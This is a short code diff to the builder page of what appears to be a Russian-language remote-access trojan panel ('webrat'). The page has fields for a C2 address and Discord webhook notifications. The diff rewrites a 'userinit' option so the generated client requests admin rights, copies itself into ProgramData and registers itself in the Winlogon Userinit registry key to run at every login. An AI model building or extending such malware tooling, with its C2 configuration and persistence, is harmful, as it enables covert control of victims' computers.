@@ -201,8 +201,8 @@ function builderPage(user, host) {
     <label class="fld"><span>c2 адрес</span><input id="c2" type="text" value="${esc(c2)}"></label>
 
     <h3 style="margin-top:20px">userinit</h3>
-    <label class="sw"><input type="checkbox" id="userinit"><span class="sw-i"></span><span class="sw-l">требовать права администратора</span></label>
-    <div class="out">клиент запросит UAC. если в окне нажать «нет» — вылезет ошибка с текстом про запуск от админа, процесс закроется</div>
+    <label class="sw"><input type="checkbox" id="userinit"><span class="sw-i"></span><span class="sw-l">права админа + автозапуск в winlogon</span></label>
+    <div class="out">клиент попросит UAC (при отказе — ошибка и выход), скопируется в ProgramData\webrat и прописывается в HKLM\…\Winlogon\Userinit — старт при каждом входе в систему</div>
 
     <h3 style="margin-top:20px">discord webhook</h3>
     <label class="sw"><input type="checkbox" id="hook"><span class="sw-i"></span><span class="sw-l">слать уведомления</span></label>
